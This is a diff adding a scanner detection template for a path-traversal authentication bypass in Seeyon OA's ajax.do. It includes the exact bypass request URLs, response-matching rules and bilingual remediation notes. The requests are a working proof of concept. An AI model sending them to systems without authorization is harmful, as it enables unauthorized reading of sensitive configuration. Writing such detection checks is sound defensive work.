@@ -1,0 +1,111 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-xopc-seeyon-oa-ajax-do-idor
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /seeyon/thirdpartyController.do.css/..;/ajax.do
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 利用 .css/..;/ 路径穿越绕过鉴权访问 ajax.do
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /seeyon/personalBind.do.jpg/..;/ajax.do?method=ajaxAction&managerName=mMOneProfileManager&managerMethod=getOAProfile
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 同型路径绕过调用 getOAProfile 读取用户配置信息
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 0
+    Target: status
+    Condition: contains
+    Content: '200'
+    Logic: ''
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: java.lang.NullPointerException:null
+    Logic: and
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: 1
+    Target: status
+    Condition: contains
+    Content: '200'
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: MMOneProfile
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: serverIdentifier
+    Logic: and
+    SpecialRules: []
+  - MatchType: header
+    ResponseIndex: 1
+    Target: header
+    Condition: contains
+    Content: application/json
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: ''
+CvssScore: '8.2'
+Fingerprint: ''
+Lang: [java]
+Tags: [unauth]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 致远 OA ajax.do 未授权访问（路径穿越绕过鉴权）
+    Description: |
+      致远 OA 的 ajax.do 等接口鉴权过滤器存在缺陷，通过 .css/..;/、.jpg/..;/
+      等路径变形可绕过登录校验直接访问 AJAX 管理接口，未授权调用任意 Manager
+      方法读取敏感配置。
+      判定依据（**强特征回显**）：第 1 步 /seeyon/thirdpartyController.do.css/..;/ajax.do
+      返回 200 且回显 java.lang.NullPointerException:null（未授权可达的标志性异常）；
+      第 2 步 getOAProfile 调用返回 application/json 并包含 MMOneProfile 与
+      serverIdentifier 字段——为该接口专属返回结构，两步同时命中误报率低。
+      已知边界：仅读取配置信息无破坏性；修复版过滤器补全后返回 302 跳登录（漏报）。
+    Solution: |
+      升级致远 OA 到官方修复版本；在 WAF/反向代理上拦截含 ..;/ 与 .css/..; 等
+      路径变形的请求，对 ajax.do 强制鉴权。
+  en:
+    Name: Seeyon OA ajax.do Unauthenticated Access (Path-Traversal Auth Bypass)
+    Description: |
+      The auth filter of Seeyon OA's ajax.do family is flawed; path variants like
+      .css/..;/ and .jpg/..;/ bypass the login check and reach AJAX management endpoints,
+      invoking arbitrary Manager methods to read sensitive configuration.
+      Detection (strong echo): step 1 /seeyon/thirdpartyController.do.css/..;/ajax.do
+      returns 200 with java.lang.NullPointerException:null (the signature of unauthenticated
+      reachability); step 2 getOAProfile returns application/json containing MMOneProfile
+      and serverIdentifier — the endpoint's dedicated response shape. Both steps hitting
+      together yields minimal false positives.
+      Known limits: only configuration data is read, nothing destructive; patched filters
+      return a 302 to login (false negatives).
+    Solution: |
+      Upgrade Seeyon OA to the official fixed build; block ..;/ and .css/..; path variants
+      at the WAF/reverse proxy and enforce authentication on ajax.do.
